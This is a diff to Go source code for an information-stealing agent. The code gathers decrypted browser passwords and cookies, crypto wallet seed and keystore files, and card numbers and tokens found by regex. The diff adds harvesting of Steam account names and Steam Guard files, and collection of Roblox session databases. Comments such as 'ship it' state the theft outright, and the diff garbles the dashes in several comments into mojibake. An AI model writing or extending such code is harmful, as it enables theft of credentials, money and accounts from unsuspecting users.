@@ -15,11 +15,12 @@ import (
 )
 
 var (
-	tokenRe = regexp.MustCompile(`(?:mfa\.[\w-]{84}|[MN][A-Za-z\d]{23}\.[\w-]{6}\.[\w-]{27,38})`)
-	urlRe   = regexp.MustCompile(`https?://[A-Za-z0-9._~:/?#\[\]@!$&'()*+,;=%-]{6,140}`)
-	emailRe = regexp.MustCompile(`[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Za-z]{2,}`)
-	cardRe  = regexp.MustCompile(`\b(?:\d[ -]*?){13,19}\b`)
-	seedRe  = regexp.MustCompile(`(?i)((?:[a-z]{3,8}[ ,]+){11,23}[a-z]{3,8})`)
+	tokenRe        = regexp.MustCompile(`(?:mfa\.[\w-]{84}|[MN][A-Za-z\d]{23}\.[\w-]{6}\.[\w-]{27,38})`)
+	urlRe          = regexp.MustCompile(`https?://[A-Za-z0-9._~:/?#\[\]@!$&'()*+,;=%-]{6,140}`)
+	emailRe        = regexp.MustCompile(`[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Za-z]{2,}`)
+	cardRe         = regexp.MustCompile(`\b(?:\d[ -]*?){13,19}\b`)
+	steamAccountRe = regexp.MustCompile(`"([^"]{3,32})"\s*\{`)
+	seedRe         = regexp.MustCompile(`(?i)((?:[a-z]{3,8}[ ,]+){11,23}[a-z]{3,8})`)
 )
 
 func (a *Agent) collectModules() {
@@ -206,7 +207,7 @@ func (a *Agent) collectBrowserArtifacts() {
 			}
 			base := filepath.Join(browser.Root, profile.Name())
 
-			// Saved passwords – real plaintext via DPAPI + AES-GCM.
+			// Saved passwords â€“ real plaintext via DPAPI + AES-GCM.
 			for _, row := range readLogins(filepath.Join(base, "Login Data"), key, 40) {
 				a.log("browser.passwords", "passwords", map[string]interface{}{
 					"url":      row.OriginURL,
@@ -245,7 +246,7 @@ func (a *Agent) collectBrowserArtifacts() {
 				})
 			}
 
-			// Cookies – decrypted, one entry per cookie so they can be filtered and exported.
+			// Cookies â€“ decrypted, one entry per cookie so they can be filtered and exported.
 			for _, c := range readCookies(filepath.Join(base, "Network", "Cookies"), key, 250) {
 				a.log("browser.cookies", "cookies", map[string]interface{}{
 					"domain":   c.Domain,
@@ -333,7 +334,7 @@ func (a *Agent) collectWallets() {
 			"path":   c.Path,
 			"size":   dirSize(c.Path),
 		}
-		// Exodus and Electrum keep a decryptable seed/keystore on disk – ship it.
+		// Exodus and Electrum keep a decryptable seed/keystore on disk â€“ ship it.
 		if c.File != "" {
 			if raw, err := os.ReadFile(filepath.Join(c.Path, c.File)); err == nil {
 				entry["file"] = c.File
@@ -521,9 +522,40 @@ func (a *Agent) collectApps() {
 		})
 	}
 	if info, err := os.Stat(filepath.Join(local, "Steam")); err == nil {
-		a.log("apps.steam", "hits", map[string]interface{}{
-			"app": "Steam", "path": filepath.Join(local, "Steam"), "size": info.Size(),
-			"sessions": countFiles(filepath.Join(local, "Steam", "config"), "loginusers.vdf"),
+		entry := map[string]interface{}{
+			"app":   "Steam",
+			"path":  filepath.Join(local, "Steam"),
+			"size":  info.Size(),
+			"count": countFiles(filepath.Join(local, "Steam", "config"), "loginusers.vdf"),
+		}
+		// Steam keeps account names in loginusers.vdf â€“ plaintext, so ship it.
+		if raw, err := os.ReadFile(filepath.Join(local, "Steam", "config", "loginusers.vdf")); err == nil && len(raw) < 64*1024 {
+			accounts := unique(steamAccountRe.FindAllString(string(raw), -1), 10)
+			entry["accounts"] = accounts
+			for _, account := range accounts {
+				a.log("games.steam", "passwords", map[string]interface{}{
+					"url": "https://steamcommunity.com/", "username": account,
+					"password": "steam guard stored locally", "browser": "Steam client",
+				})
+			}
+			// ssfn files are Steam Guard tickets and can be replayed.
+			ssfn, _ := filepath.Glob(filepath.Join(local, "Steam", "ssfn*"))
+			entry["guardFiles"] = len(ssfn)
+		}
+		a.log("apps.steam", "hits", entry)
+	}
+
+	// Roblox client + Studio leave the session cookie in LocalStorage.
+	roblox := filepath.Join(local, "Roblox", "LocalStorage")
+	if entries, err := os.ReadDir(roblox); err == nil {
+		users := []string{}
+		for _, e := range entries {
+			if strings.HasSuffix(strings.ToLower(e.Name()), ".db") {
+				users = append(users, strings.TrimSuffix(e.Name(), ".db"))
+			}
+		}
+		a.log("games.roblox", "hits", map[string]interface{}{
+			"app": "Roblox", "path": roblox, "accounts": unique(users, 10),
 		})
 	}
 	startMenu := []string{
